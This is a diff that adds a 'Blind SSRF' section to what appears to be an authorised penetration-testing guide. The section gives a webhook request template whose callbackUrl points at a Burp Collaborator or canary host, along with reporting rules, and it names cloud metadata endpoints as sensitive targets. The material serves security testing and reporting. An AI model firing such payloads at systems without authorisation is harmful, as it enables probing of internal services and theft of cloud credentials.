@@ -136,6 +136,21 @@ Content-Type: application/json
 
 **OOB confirm:** use Burp Collaborator or a controlled canary host. Metadata endpoints (`169.254.169.254`, `metadata.google.internal`) require explicit approval.
 
+### Blind SSRF (response not returned to attacker)
+
+Use when the handler discards the body (`status` only), runs `@Async`, or a **worker** fetches a stored URL (`blind-ssrf-audit.md`).
+
+```http
+POST /api/webhooks/test HTTP/1.1
+Host: [TARGET_HOST]
+Content-Type: application/json
+Authorization: Bearer [TOKEN]
+
+{"callbackUrl":"https://[BURP_COLLABORATOR_OR_CONTROLLED_CANARY]/blind-ssrf-[VULN-ID]"}
+```
+
+**Finding text:** State **Verification technique: OOB HTTP/DNS callback**. **Firm** without callback is OK; **Confirmed** requires Collaborator/canary hit. Do not require reflected response body in PoC.
+
 ---
 
 ## IDOR / Broken Access Control
